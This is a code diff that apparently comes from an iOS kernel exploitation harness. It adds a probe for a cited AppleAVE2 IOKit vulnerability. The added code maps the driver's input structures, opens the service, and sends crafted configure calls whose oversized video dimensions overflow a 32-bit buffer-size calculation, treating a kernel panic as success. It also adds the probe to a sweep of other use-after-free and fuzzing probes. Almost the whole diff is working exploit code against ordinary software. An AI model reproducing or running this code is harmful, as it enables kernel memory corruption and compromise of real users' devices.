@@ -2019,6 +2019,168 @@ static void necp_uaf_probe(void)
     close(fd);
 }
 
+// ===== CVE-2026-64747 AppleAVE2UserClient direct IOKit probe =====
+// Wire format RE'd from macOS kext 905.40.1 (github.com/eddinos2/CVE-2026-64747).
+// iOS 18.7.8 kext = 803.73.1 (from kernelcache Info.plist). Selector table may
+// differ on iOS - we probe shapes first, then fire create+configure.
+// Overflow: 32-bit LRB work-buffer calc wraps at w=64656 h=8080 in the
+// HEVC-10bit-multipass (mode-5) path -> undersized DART buffer.
+#define AVE2_SEL_CREATE     1u
+#define AVE2_SEL_CONFIGURE  4u
+#define AVE2_CREATE_IN      0x920u
+#define AVE2_CREATE_OUT     0x28u
+#define AVE2_CFG_IN         0x1a0a0u
+#define AVE2_CFG_OUT        0x20u
+#define AVE2_OFF_VERSION    0x28u    // char[15] kext version
+#define AVE2_OFF_LOGIDX     0x808u   // u64 monotonic
+#define AVE2_OFF_LOGLEVEL   0x910u   // s32 >= 1
+#define AVE2_OFF_LOGCOUNT   0x914u   // s32 > 0
+#define AVE2_OFF_ENCTYPE    0x918u   // s32 = 1 (HEVC)
+#define AVE2_OFF_DATACNT    0x10u    // s64 >= 0
+#define AVE2_OFF_PRIORITY   0x350u   // s32, (p+100)<0x12d
+#define AVE2_OFF_WIDTH      0xd90u   // s32
+#define AVE2_OFF_HEIGHT     0xd94u   // s32
+#define AVE2_OFF_SLICES     0x2ffcu   // (slices-1)<0x20
+#define AVE2_OFF_P6         0x2f64u  // chroma = 2 (4:2:0)
+#define AVE2_OFF_P8         0x2f68u  // bit depth = 10
+#define AVE2_OFF_P9FLAG     0x2f74u  // byte bit0 = 0
+#define AVE2_OFF_ENC_ECHO   0x3204u  // == session encType = 1
+#define AVE2_OFF_NUMLAYERS  0x312cu  // in {1,2}
+#define AVE2_OFF_NUMVIEWS   0x3130u  // in {1,2}
+#define AVE2_OFF_SUBLAYERS  0x5a0u   // < 9
+#define AVE2_OFF_CHROMAFMT  0x6860u  // HEVC chroma fmt u32
+
+static void wr32(uint8_t *b, size_t off, uint32_t v)
+{ memcpy(b + off, &v, 4); }
+static void wr64(uint8_t *b, size_t off, uint64_t v)
+{ memcpy(b + off, &v, 8); }
+
+typedef struct {
+    io_connect_t conn;
+    uint8_t *in;
+    mach_port_t wake;
+    io_connect_async_ref_t ref;
+    kern_return_t kr;
+    unsigned char out[0x20];
+    size_t outsz;
+} ave2_async_t;
+
+static void *ave2_async_thr(void *arg)
+{
+    ave2_async_t *a = (ave2_async_t *)arg;
+    a->kr = IOConnectCallAsyncStructMethod(a->conn, AVE2_SEL_CONFIGURE,
+                                          a->wake, &a->ref,
+                                          a->in, AVE2_CFG_IN,
+                                          a->out, &a->outsz);
+    return NULL;
+}
+
+static void ave2uc_probe(void)
+{
+    printf("[i] ave2uc: CVE-2026-64747 IOKit probe start\n");
+    io_service_t svc = iosvc_find("AppleAVE2Driver");
+    if (!svc) svc = iosvc_find("AppleAVE2");
+    if (!svc) { printf("[i] ave2uc: no AppleAVE2 service\n");
+                sum_line("ave2uc: service not found"); return; }
+    io_connect_t conn = 0;
+    kern_return_t okr = IOServiceOpen(svc, mach_task_self(), 1, &conn);
+    printf("[i] ave2uc: open type=1 kr=0x%x conn=%u\n", okr, conn);
+    if (okr != KERN_SUCCESS || !conn) {
+        sum_line("ave2uc: open failed kr=0x%x", okr); return; }
+
+    // shape probe: sels 1..10, in sizes from macOS table
+    static const uint32_t insz[] = {0x920,0x28,0x38,0x1a0a0,0x1a0b0,
+                                    0x30,0x30,0x30,0x30,0x30};
+    static const uint32_t outsz[] = {0x28,0x20,0x20,0x20,0x150,
+                                     0x20,0x20,0x20,0x20,0x20};
+    for (uint32_t s = 1; s <= 10; s++) {
+        uint8_t *bin = calloc(1, insz[s-1]);
+        uint8_t bout[0x150]; size_t bosz = outsz[s-1];
+        kern_return_t kr = IOConnectCallStructMethod(conn, s, bin, insz[s-1],
+                                                    bout, &bosz);
+        printf("[i] ave2uc: sel%u in=0x%x out=0x%zx kr=0x%x\n",
+               s, insz[s-1], bosz, kr);
+        free(bin);
+    }
+
+    // session create (sel1)
+    uint8_t cin[AVE2_CREATE_IN]; memset(cin, 0, sizeof(cin));
+    memcpy(cin + AVE2_OFF_VERSION, "803.73.1", 8);   // iOS kext version
+    wr64(cin, AVE2_OFF_LOGIDX, 0x1000);
+    wr32(cin, AVE2_OFF_LOGLEVEL, 1);
+    wr32(cin, AVE2_OFF_LOGCOUNT, 1);
+    wr32(cin, AVE2_OFF_ENCTYPE, 1);
+    uint8_t cout[AVE2_CREATE_OUT]; size_t cosz = sizeof(cout);
+    kern_return_t ckr = IOConnectCallStructMethod(conn, AVE2_SEL_CREATE,
+                                                 cin, sizeof(cin), cout, &cosz);
+    uint64_t cookie = 0; uint32_t cstatus = 0xffffffff;
+    if (cosz >= 0x20) {
+        memcpy(&cookie, cout, 8);
+        memcpy(&cstatus, cout + 0x18, 4);
+    }
+    printf("[i] ave2uc: create kr=0x%x st=0x%x cookie=0x%llx\n",
+           ckr, cstatus, (unsigned long long)cookie);
+    sum_line("ave2uc: create kr=0x%x st=0x%x cookie=0x%llx",
+             ckr, cstatus, (unsigned long long)cookie);
+    if (ckr != KERN_SUCCESS || cstatus != 0) {
+        printf("[i] ave2uc: create rejected - trying configure anyway\n");
+    }
+
+    // configure (sel4) - try sync first, then async (macOS gate wants async)
+    uint8_t *cfg = calloc(1, AVE2_CFG_IN);
+    wr64(cfg, AVE2_OFF_DATACNT, 0);
+    wr32(cfg, AVE2_OFF_PRIORITY, 0);
+    wr32(cfg, AVE2_OFF_WIDTH, 64656);
+    wr32(cfg, AVE2_OFF_HEIGHT, 8080);
+    wr32(cfg, AVE2_OFF_SLICES, 1);
+    wr32(cfg, AVE2_OFF_P6, 2);
+    wr32(cfg, AVE2_OFF_P8, 10);
+    wr32(cfg, AVE2_OFF_ENC_ECHO, 1);
+    wr32(cfg, AVE2_OFF_NUMLAYERS, 1);
+    wr32(cfg, AVE2_OFF_NUMVIEWS, 1);
+    wr32(cfg, AVE2_OFF_SUBLAYERS, 0);
+    wr32(cfg, AVE2_OFF_CHROMAFMT, 0);
+
+    uint8_t o4[AVE2_CFG_OUT]; size_t o4sz = sizeof(o4);
+    kern_return_t k4 = IOConnectCallStructMethod(conn, AVE2_SEL_CONFIGURE,
+                                               cfg, AVE2_CFG_IN, o4, &o4sz);
+    printf("[i] ave2uc: cfg sync kr=0x%x\n", k4);
+    sum_line("ave2uc: cfg sync kr=0x%x", k4);
+
+    if (k4 == 0xe00002bc || k4 == kIOReturnBadArgument || k4 == kIOReturnUnsupported) {
+        // async path: needs a wake port
+        mach_port_t wake = MACH_PORT_NULL;
+        if (mach_port_allocate(mach_task_self(), MACH_PORT_RIGHT_RECEIVE, &wake) == KERN_SUCCESS) {
+            ave2_async_t a; memset(&a, 0, sizeof(a));
+            a.conn = conn; a.in = cfg; a.wake = wake;
+            a.outsz = sizeof(a.out);
+            pthread_t th;
+            pthread_create(&th, NULL, ave2_async_thr, &a);
+            pthread_detach(th);
+            usleep(3000000);   // give kernel 3s to chew the configure
+            printf("[i] ave2uc: async submit kr=0x%x (waiting)\n", a.kr);
+            sum_line("ave2uc: cfg async submit kr=0x%x", a.kr);
+            // IOConnectComplete would block; kernel panic is the success signal
+            usleep(2000000);
+            mach_port_deallocate(mach_task_self(), wake);
+        }
+    }
+
+    // variant: smaller dims that still stress 32-bit math, sync
+    wr32(cfg, AVE2_OFF_WIDTH, 8192);
+    wr32(cfg, AVE2_OFF_HEIGHT, 8192);
+    memset(o4, 0, sizeof(o4)); o4sz = sizeof(o4);
+    k4 = IOConnectCallStructMethod(conn, AVE2_SEL_CONFIGURE,
+                                 cfg, AVE2_CFG_IN, o4, &o4sz);
+    printf("[i] ave2uc: cfg 8192x8192 sync kr=0x%x\n", k4);
+    sum_line("ave2uc: cfg 8192x8192 kr=0x%x", k4);
+
+    free(cfg);
+    IOServiceClose(conn);
+    IOObjectRelease(svc);
+    sum_line("ave2uc: done - kernel alive");
+}
+
 // ===== AppleKeyStore selector fuzz =====
 // census: all 8 types OPEN; sel0/sel1 return kr=0 on zeroed 128B struct.
 // Not gated - driver parses input. Fuzz struct sizes + scalar combos,
@@ -2200,6 +2362,7 @@ static void keystore_probe(void)
         SWEEP_PHASE(iosurface_accel_recon); // 64760 IOSurfaceAccelerator kernel state leak
         SWEEP_PHASE(jpeg_uaf_probe);    // 43816 async+close UAF - BEFORE fuzz wedges queue
         SWEEP_PHASE(jpeg_fuzz43816);    // 43816 field/bufsize/jpegmut/churn fuzz
+        SWEEP_PHASE(ave2uc_probe);      // 64747 AppleAVE2 LRB 32-bit overflow - BEFORE necp
         SWEEP_PHASE(necp_uaf_probe);    // 43778 NECP flow_registration dual-free race - LAST, may panic
 #undef SWEEP_PHASE
         sum_line("=== SWEEP COMPLETE - kernel alive ===");
